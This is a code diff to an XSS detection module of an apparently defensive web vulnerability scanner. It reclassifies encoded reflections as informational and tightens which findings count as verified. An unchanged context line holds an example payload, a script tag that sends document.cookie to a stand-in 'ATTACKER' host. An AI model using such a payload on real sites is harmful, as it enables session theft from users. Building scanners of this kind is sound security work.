@@ -174,10 +174,12 @@ def _finding(where: str, ctx: str, payload: str, severity: Severity, confidence:
              proof_url: str | None = None, evidence: list[str] | None = None,
              kind: str = "Reflected") -> Finding:
     verb = "stored and reflected" if kind == "Stored" else "reflected"
-    if severity == Severity.LOW:
-        title = f"{kind} Input (encoded): {where}"
-        desc = (f"Input to {where} is {verb} in the response but its special characters are "
-                "encoded, so it is likely not exploitable. Verify the exact context manually.")
+    if severity != Severity.HIGH:
+        title = f"{kind} Input Reflected (encoded, informational): {where}"
+        desc = (f"Input to {where} is {verb} in the response but its special characters are encoded for "
+                "the detected context(s), so no breakout was possible. This is informational — a "
+                "reflection point to keep in mind, not a confirmed vulnerability (the browser-verified "
+                "pass catches encoded-but-executable cases separately).")
     else:
         title = f"{kind} XSS: {where} [{_CTX_LABEL.get(ctx, ctx)}]"
         desc = (f"Input to {where} is {verb} in a {_CTX_LABEL.get(ctx, ctx)} context and a breakout "
@@ -192,7 +194,7 @@ def _finding(where: str, ctx: str, payload: str, severity: Severity, confidence:
     if proof_url:
         raw["proof_url"] = proof_url
     # Only a confirmed (breakout) reflected XSS is exploitable — the encoded LOW case is not.
-    if severity != Severity.LOW:
+    if severity == Severity.HIGH:
         raw["verified"] = True
         raw["verification"] = (f"breakout payload survived unencoded in a "
                                f"{_CTX_LABEL.get(ctx, ctx)} context")
@@ -204,7 +206,7 @@ def _finding(where: str, ctx: str, payload: str, severity: Severity, confidence:
              "command": '<script>new Image().src="https://ATTACKER/c?"+document.cookie</script>'},
         ]
     ctx_rec = _CTX_REMEDIATION.get(ctx)
-    if ctx_rec and severity != Severity.LOW:
+    if ctx_rec and severity == Severity.HIGH:
         recommendation = (ctx_rec + " Prefer an auto-escaping template engine, and add a strict "
                           "Content-Security-Policy as defence in depth.")
     else:
@@ -243,8 +245,8 @@ def _probe(inject: InjectFn, where: str,
                     r2, indicator=f"breakout survived unencoded in {_CTX_LABEL.get(ctx, ctx)} context")
                 return _finding(where, ctx, payload, Severity.HIGH, "high", proof_url, evidence)
 
-    # Reflected but no breakout achieved → likely encoded/sanitised.
-    return _finding(where, "reflected", canary, Severity.LOW, "low",
+    # Reflected but no breakout achieved → encoded/sanitised, informational only (not an alert).
+    return _finding(where, "reflected", canary, Severity.INFO, "low",
                     evidence=[f"injected into {where}: {ev.note(canary)[:80]}"]
                     + ev.from_response(resp, indicator="canary reflected but special characters encoded"))
 
@@ -293,8 +295,8 @@ def _probe_stored(engine: ScanEngine, form: Form, field: str) -> Finding | None:
                     r2, indicator=f"stored breakout survived in {_CTX_LABEL.get(ctx, ctx)} context")
                 return _finding(where, ctx, payload, Severity.HIGH, "high", evidence=evidence, kind="Stored")
 
-    # Stored and echoed, but special characters were encoded → not exploitable as-is.
-    return _finding(where, "reflected", canary, Severity.LOW, "low", kind="Stored",
+    # Stored and echoed, but special characters were encoded → informational only, not an alert.
+    return _finding(where, "reflected", canary, Severity.INFO, "low", kind="Stored",
                     evidence=[f"submitted to '{field}': {ev.note(canary)[:80]}",
                               f"value stored and echoed on {target_url} but special characters encoded"]
                     + ev.from_response(base, indicator="stored value reflected but encoded"))
@@ -407,12 +409,15 @@ def run(engine: ScanEngine) -> list[Finding]:
                 findings.append(dom_xss.to_finding(hit))
                 if hit.vector in ("param", "form"):
                     verified_names.add(_input_name(hit.field) or hit.field)
-            # A browser-verified HIGH for an input supersedes the httpx "reflected but encoded" LOW for
-            # the same input name (e.g. a GET form field feeding an event-handler attribute, where the
-            # server entity-encodes the quote but the browser decodes it before running the JS).
+            # A browser-verified HIGH for an input supersedes the httpx "reflected but encoded"
+            # informational note for the same input name (e.g. a GET form field feeding an
+            # event-handler attribute, where the server entity-encodes the quote but the browser
+            # decodes it before running the JS). Match the encoded note by its context marker so other
+            # INFO summaries (no reflection / browser-unavailable) are never removed.
             if verified_names:
                 findings = [f for f in findings if not (
-                    f.severity == Severity.LOW
+                    f.severity == Severity.INFO
+                    and f.raw.get("context") == "reflected"
                     and _input_name(f.raw.get("location") or "") in verified_names)]
         else:
             findings.append(Finding(
